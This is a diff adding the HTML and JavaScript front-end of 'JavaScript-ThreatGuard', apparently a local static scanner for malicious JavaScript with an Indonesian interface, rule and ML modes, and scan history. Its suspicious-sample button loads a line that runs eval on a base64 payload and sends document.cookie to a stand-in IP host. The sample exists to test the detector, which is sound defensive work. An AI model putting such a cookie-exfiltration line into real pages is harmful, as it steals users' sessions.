@@ -1,0 +1,253 @@
+﻿<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>JavaScript-ThreatGuard (Local MVP)</title>
+  <style>
+    :root { --bg:#0f172a; --panel:#111827; --muted:#94a3b8; --text:#e5e7eb; --accent:#22c55e; --warn:#f59e0b; --bad:#ef4444; --line:#243244; }
+    *{box-sizing:border-box} body{margin:0;font-family:system-ui,-apple-system,Segoe UI,Roboto,Arial,sans-serif;background:linear-gradient(180deg,#0b1220,#0f172a);color:var(--text)}
+    .wrap{max-width:1200px;margin:0 auto;padding:20px}
+    h1{margin:0 0 6px;font-size:22px} .sub{color:var(--muted);margin-bottom:18px;font-size:13px}
+    .grid{display:grid;grid-template-columns:1.2fr .8fr;gap:16px} @media(max-width:980px){.grid{grid-template-columns:1fr}}
+    .card{background:rgba(17,24,39,.9);border:1px solid var(--line);border-radius:10px;padding:14px}
+    label{display:block;font-size:12px;color:var(--muted);margin:8px 0 4px}
+    input,textarea,select{width:100%;background:#0b1220;color:var(--text);border:1px solid #2b3a50;border-radius:8px;padding:9px 10px;font:inherit}
+    textarea{min-height:260px;font-family:ui-monospace,SFMono-Regular,Consolas,monospace;font-size:12px;line-height:1.45}
+    .row{display:flex;gap:10px}.row>*{flex:1}
+    .btns{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap}
+    button{background:#1f2937;color:var(--text);border:1px solid #334155;border-radius:8px;padding:9px 12px;cursor:pointer;font-weight:600}
+    button.primary{background:#14532d;border-color:#166534} button:hover{filter:brightness(1.08)}
+    .pill{display:inline-block;padding:2px 8px;border-radius:999px;font-size:12px;font-weight:700}
+    .Benign{background:#052e1a;color:#86efac}.Malicious{background:#3a0d0d;color:#fca5a5}.Unknown{background:#3a2a0a;color:#fcd34d}
+    .muted{color:var(--muted)} .small{font-size:12px}
+    pre{white-space:pre-wrap;word-break:break-word;background:#0b1220;border:1px solid #223047;border-radius:8px;padding:10px;font-size:12px;max-height:280px;overflow:auto}
+    table{width:100%;border-collapse:collapse;font-size:12px} th,td{padding:8px 6px;border-bottom:1px solid #1f2b3d;text-align:left;vertical-align:top}
+    th{color:var(--muted);font-weight:600} tr:hover td{background:#0c1524}
+    .stat{display:flex;gap:10px;flex-wrap:wrap}.stat .box{background:#0b1220;border:1px solid #223047;border-radius:8px;padding:8px 10px;min-width:90px}
+    .box .n{font-size:20px;font-weight:800}.box .l{font-size:11px;color:var(--muted)}
+    a{color:#93c5fd}
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <h1>JavaScript-ThreatGuard <span class="muted" style="font-size:14px">(Local MVP)</span></h1>
+    <div class="sub">Analisis statis Malicious JavaScript (rule-based + ML TF-IDF, tanpa eksekusi kode). Backend: <code>/api/v1</code> · <a href="/docs" target="_blank">API Docs</a></div>
+
+    <div class="grid">
+      <div class="card">
+        <div class="row">
+          <div>
+            <label>Local Token (X-ThreatGuard-Token) — wajib jika token dikonfigurasi</label>
+            <input id="token" type="password" placeholder="Tempel token lokal dari .env" />
+          </div>
+          <div>
+            <label>Filename (opsional)</label>
+            <input id="filename" placeholder="contoh: sample.js" />
+          </div>
+        </div>
+        <div class="row">
+          <div>
+            <label>Mode Analisis</label>
+            <select id="mode">
+              <option value="RULE-ONLY">RULE-ONLY (aturan/heuristik)</option>
+              <option value="ML-ONLY">ML-ONLY (model ML)</option>
+              <option value="HYBRID">HYBRID (Rule + ML)</option>
+            </select>
+          </div>
+          <div>
+            <label>Model ML (untuk ML-ONLY / HYBRID)</label>
+            <select id="modelName">
+              <option value="lr_tfidf">lr_tfidf (Logistic Regression)</option>
+              <option value="svm_tfidf">svm_tfidf (Linear SVM)</option>
+            </select>
+          </div>
+        </div>
+        <label>Source URL (opsional)</label>
+        <input id="sourceUrl" placeholder="https://contoh situs/s.js" />
+        <label>Kode JavaScript</label>
+        <textarea id="code" spellcheck="false" placeholder="Tempel kode JavaScript di sini..."></textarea>
+        <div class="btns">
+          <button class="primary" id="scanBtn">Analisis</button>
+          <button id="sampleBenign">Contoh Benign</button>
+          <button id="sampleBad">Contoh Mencurigakan</button>
+          <button id="clearBtn">Bersihkan</button>
+        </div>
+        <div id="status" class="small muted" style="margin-top:8px"></div>
+      </div>
+
+      <div class="card">
+        <div style="display:flex;justify-content:space-between;align-items:center;gap:8px">
+          <strong>Hasil Analisis</strong>
+          <span id="verdictPill" class="pill Unknown">-</span>
+        </div>
+        <div class="stat" style="margin-top:10px">
+          <div class="box"><div class="n" id="risk">-</div><div class="l">Risk Score</div></div>
+          <div class="box"><div class="n" id="conf">-</div><div class="l">Confidence</div></div>
+          <div class="box"><div class="n" id="modeOut">-</div><div class="l">Mode</div></div>
+          <div class="box"><div class="n" id="modelOut" style="font-size:13px">-</div><div class="l">Model ML</div></div>
+        </div>
+        <label>Alasan / Bukti Aturan</label>
+        <pre id="reasons">Belum ada analisis.</pre>
+        <label>Ringkasan Fitur (AST/indikator)</label>
+        <pre id="features">-</pre>
+      </div>
+    </div>
+
+    <div class="card" style="margin-top:16px">
+      <div style="display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap">
+        <strong>Riwayat Scan</strong>
+        <div class="btns" style="margin:0">
+          <button id="refreshBtn">Refresh</button>
+          <button id="cleanupBtn">Cleanup Retensi</button>
+        </div>
+      </div>
+      <div class="stat" style="margin:10px 0" id="stats"></div>
+      <div style="overflow:auto">
+        <table>
+          <thead><tr><th>ID</th><th>Waktu</th><th>Verdict</th><th>Risk</th><th>Conf</th><th>Mode</th><th>File/URL</th><th>Hash</th><th>Aksi</th></tr></thead>
+          <tbody id="history"><tr><td colspan="9" class="muted">Memuat...</td></tr></tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+<script>
+const $ = (id) => document.getElementById(id);
+const tokenKey = 'tg_local_token';
+$('token').value = localStorage.getItem(tokenKey) || '';
+$('token').addEventListener('input', e => localStorage.setItem(tokenKey, e.target.value));
+
+function headers() {
+  const h = {'Content-Type': 'application/json'};
+  const t = $('token').value.trim();
+  if (t) h['X-ThreatGuard-Token'] = t;
+  return h;
+}
+
+function esc(s){ return (s??'').toString().replace(/[&<>"']/g, m=>({ '&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;' }[m])); }
+function pill(v){ const el=$('verdictPill'); el.textContent=v||'-'; el.className='pill ' + (v||'Unknown'); }
+
+async function loadModels() {
+  try {
+    const res = await fetch('/api/v1/scans/models', {headers: headers()});
+    if (!res.ok) return;
+    const data = await res.json();
+    const models = data.models || {};
+    const sel = $('modelName');
+    const current = sel.value;
+    sel.innerHTML = '';
+    Object.values(models).forEach(m => {
+      const opt = document.createElement('option');
+      opt.value = m.name;
+      opt.textContent = `${m.name} (${m.filename})${m.available ? '' : ' [missing]'}`;
+      sel.appendChild(opt);
+    });
+    if ([...sel.options].some(o => o.value === current)) sel.value = current;
+  } catch (_) { /* ignore */ }
+}
+
+async function scan() {
+  const code = $('code').value;
+  if (!code.trim()) { $('status').textContent = 'Kode kosong.'; return; }
+  $('status').textContent = 'Menganalisis...';
+  try {
+    const res = await fetch('/api/v1/scans/malicious-js', {
+      method:'POST', headers: headers(),
+      body: JSON.stringify({
+        source_code: code,
+        filename: $('filename').value || null,
+        source_url: $('sourceUrl').value || null,
+        mode: $('mode').value,
+        model_name: $('modelName').value
+      })
+    });
+    const data = await res.json();
+    if (!res.ok) throw new Error(data.detail || JSON.stringify(data));
+    renderResult(data);
+    $('status').textContent = 'Selesai. Scan ID #' + data.id;
+    await loadHistory();
+  } catch (e) {
+    $('status').textContent = 'Error: ' + e.message;
+  }
+}
+
+function renderResult(d){
+  pill(d.verdict);
+  $('risk').textContent = d.risk_score;
+  $('conf').textContent = d.confidence;
+  $('modeOut').textContent = d.mode;
+  $('modelOut').textContent = d.evidence?.model_name || (d.mode === 'RULE-ONLY' ? '-' : '-');
+  $('reasons').textContent = (d.reasons||[]).map(r => `[${r.severity}] (+${r.points}) ${r.rule} - ${r.message}${r.data? ' | data='+JSON.stringify(r.data):''}`).join('\n') || '-';
+  const f = d.features || {};
+  const summary = {
+    parse: f.parse, counts: f.counts,
+    strings: {max_length: f.strings?.max_length, base64ish_count: f.strings?.base64ish_count, ip_urls: f.strings?.ip_urls, url_count: (f.strings?.urls||[]).length},
+    obfuscation: f.obfuscation, suspicious: {network_indicators: f.suspicious?.network_indicators, hits: f.suspicious?.hits},
+    ml: f.ml || null
+  };
+  $('features').textContent = JSON.stringify(summary, null, 2);
+}
+
+async function loadHistory(){
+  try {
+    const [listRes, statsRes] = await Promise.all([
+      fetch('/api/v1/scans?limit=20', {headers: headers()}),
+      fetch('/api/v1/scans/stats', {headers: headers()})
+    ]);
+    const list = await listRes.json();
+    const stats = await statsRes.json();
+    if (!listRes.ok) throw new Error(list.detail || 'Gagal memuat riwayat');
+    $('stats').innerHTML = `<div class="box"><div class="n">${stats.total??0}</div><div class="l">Total</div></div>` +
+      Object.entries(stats.by_verdict||{}).map(([k,v])=>`<div class="box"><div class="n">${v}</div><div class="l">${esc(k)}</div></div>`).join('');
+    const rows = (list.items||[]).map(it => `<tr>
+      <td>#${it.id}</td>
+      <td class="muted">${esc((it.analyzed_at||'').replace('T',' ').replace('Z',''))}</td>
+      <td><span class="pill ${esc(it.verdict)}">${esc(it.verdict)}</span></td>
+      <td>${it.risk_score}</td><td>${it.confidence}</td>
+      <td class="muted">${esc(it.mode||'')}</td>
+      <td class="muted">${esc(it.filename||'')}${it.filename&&it.source_url?'<br>':''}${esc(it.source_url||'')}</td>
+      <td class="muted" title="${esc(it.content_hash)}">${esc((it.content_hash||'').slice(0,12))}…</td>
+      <td><button data-id="${it.id}" class="viewBtn">Lihat</button> <button data-id="${it.id}" class="delBtn">Hapus</button></td>
+    </tr>`).join('');
+    $('history').innerHTML = rows || '<tr><td colspan="9" class="muted">Belum ada data.</td></tr>';
+    document.querySelectorAll('.viewBtn').forEach(b=>b.onclick=()=>viewScan(b.dataset.id));
+    document.querySelectorAll('.delBtn').forEach(b=>b.onclick=()=>delScan(b.dataset.id));
+  } catch(e) {
+    $('history').innerHTML = `<tr><td colspan="9" class="muted">Gagal memuat: ${esc(e.message)}</td></tr>`;
+  }
+}
+
+async function viewScan(id){
+  const res = await fetch('/api/v1/scans/'+id, {headers: headers()});
+  const d = await res.json();
+  if(!res.ok){ $('status').textContent = 'Error: '+(d.detail||res.status); return; }
+  renderResult(d);
+  $('status').textContent = 'Menampilkan scan #' + d.id;
+}
+async function delScan(id){
+  if(!confirm('Hapus scan #'+id+'?')) return;
+  const res = await fetch('/api/v1/scans/'+id, {method:'DELETE', headers: headers()});
+  const d = await res.json();
+  if(!res.ok){ $('status').textContent = 'Error: '+(d.detail||res.status); return; }
+  $('status').textContent = 'Scan #'+id+' dihapus.'; loadHistory();
+}
+async function cleanup(){
+  const res = await fetch('/api/v1/scans/cleanup', {method:'POST', headers: headers()});
+  const d = await res.json();
+  $('status').textContent = res.ok ? ('Cleanup selesai. Terhapus: '+d.deleted) : ('Error: '+(d.detail||res.status));
+  loadHistory();
+}
+
+$('scanBtn').onclick = scan;
+$('refreshBtn').onclick = loadHistory;
+$('cleanupBtn').onclick = cleanup;
+$('clearBtn').onclick = ()=>{ $('code').value=''; $('status').textContent=''; };
+$('sampleBenign').onclick = ()=>{ $('filename').value='benign.js'; $('code').value = "function greet(name){\n  const msg = 'Hello, ' + name;\n  console.log(msg);\n  return msg;\n}\ngreet('world');"; };
+$('sampleBad').onclick = ()=>{ $('filename').value='suspicious.js'; $('code').value = "var payload = atob('Y29uc29sZS5sb2coJ2hpJyk7');\n// dynamic execution + exfil\n eval(payload);\nfetch('http://203.0.113.10/collect?c=' + document.cookie);\n"; };
+
+loadModels();
+loadHistory();
+</script>
+</body>
+</html>
